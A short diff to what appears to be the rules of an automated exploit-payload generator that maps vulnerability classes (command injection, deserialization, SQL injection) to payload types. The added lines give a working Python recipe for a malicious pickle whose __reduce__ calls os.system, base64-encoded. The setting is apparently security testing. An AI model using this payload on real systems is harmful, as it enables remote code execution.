@@ -2476,6 +2476,13 @@ Important rules:
       DO NOT use pickle serialization, POST /load_model, or any
       deserialization/NLTK pattern for a command injection CVE.
     - Deserialization --> use a pickle or YAML payload.
+      The payload MUST be actual malicious bytes (e.g. base64-encoded pickle
+      with __reduce__ calling os.system), NOT Python source code or a string
+      like `MARKER = '...'`.  Build the bytes with:
+        import pickle, base64, os
+        payload = base64.b64encode(
+            pickle.dumps(type('X',(),{'__reduce__':lambda s:(os.system,('cmd',))})())
+        ).decode()
       DO NOT use shell metacharacters or SQL syntax.
     - SQL Injection --> use SQL syntax (quotes, comments, UNION).
       DO NOT use pickle or shell metacharacters.
